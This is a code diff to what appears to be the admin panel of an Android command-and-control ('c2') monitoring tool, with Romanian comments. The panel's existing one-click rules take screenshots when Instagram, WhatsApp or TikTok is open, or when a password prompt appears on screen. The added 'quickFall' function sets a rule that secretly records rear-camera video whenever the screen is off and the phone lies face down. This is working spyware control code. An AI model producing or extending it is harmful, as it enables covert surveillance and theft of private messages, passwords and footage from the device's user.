@@ -3156,7 +3156,7 @@ Colectarea datelor (screenshot, audio, etc.) se face DOAR după ce regulă e eva
 <button class="mini" onclick="quickRule('Instagram','foreground_match','com.instagram.android','screenshot')">📸 Instagram</button>
 <button class="mini" onclick="quickRule('WhatsApp','foreground_match','com.whatsapp','screenshot')">💬 WhatsApp</button>
 <button class="mini" onclick="quickRule('TikTok','foreground_match','com.zhiliaoapp.musically','screenshot')">🎵 TikTok</button>
-<button class="mini" onclick="quickRule('Baterie scăzută','battery_below','15','device')">🔋 Baterie &lt;15%</button>
+<button class="mini" onclick="quickFall(60)" title="Ecran stins + telefon cu fața în jos → video cameră spate · cooldown 60s">📹 Cădere (video spate)</button>
 <button class="mini" onclick="quickRule('Parolă pe ecran','screen_keyword','parolă','screenshot')">🔑 Parolă</button>
 </div>
 <div id="ruleEditBar" style="display:none;align-items:center;gap:6px;padding:5px 8px;background:rgba(255,170,0,.08);border:1px solid var(--amber);border-radius:6px;margin-bottom:6px;font-size:11.5px">
@@ -4145,6 +4145,28 @@ async function quickRule(name,type,pattern,action){
     // Don't add if same name already exists
     if(rules.some(function(x){return x.name===name}))return alert("Regula '"+name+"' există deja.");
     rules.push({id:"r"+Date.now(),name:name,trigger:{type:type,pattern:pattern},actions:[action],cooldown_s:300,enabled:true,lastFired:null});
+    await api("/admin/api/c2/rules?uid="+encodeURIComponent(uid),{method:"PUT",body:{scope:"device",rules:rules}});
+    loadRulesPanel();
+  }catch(e){alert("eroare: "+e.message)}
+}
+// Cădere (video cameră spate): ecran stins + telefon cu fața în jos → camera_video.
+// Găsește regula de cădere existentă (screen_off + camera_video) și îi scurtează
+// cooldown-ul la cd (implicit 60s); dacă nu e, o creează. O singură regulă de cădere.
+async function quickFall(cd){
+  cd=Number(cd)||60;
+  var uid=selDev();if(!uid)return alert("Selectează un dispozitiv.");
+  try{
+    var r=await api("/admin/api/c2/rules?uid="+encodeURIComponent(uid));
+    var rules=r.device||[];
+    var i=rules.findIndex(function(x){return x.trigger&&x.trigger.type==="screen_off"&&(x.actions||[]).indexOf("camera_video")>=0;});
+    if(i>=0){
+      rules[i].cooldown_s=cd;
+      rules[i].trigger=rules[i].trigger||{};
+      rules[i].trigger.onlyflat=true;
+      if(!rules[i].name)rules[i].name="Cădere (video spate)";
+    }else{
+      rules.push({id:"r"+Date.now(),name:"Cădere (video spate)",trigger:{type:"screen_off",onlyflat:true},actions:["camera_video"],params:{},cooldown_s:cd,enabled:true,lastFired:null});
+    }
     await api("/admin/api/c2/rules?uid="+encodeURIComponent(uid),{method:"PUT",body:{scope:"device",rules:rules}});
     loadRulesPanel();
   }catch(e){alert("eroare: "+e.message)}
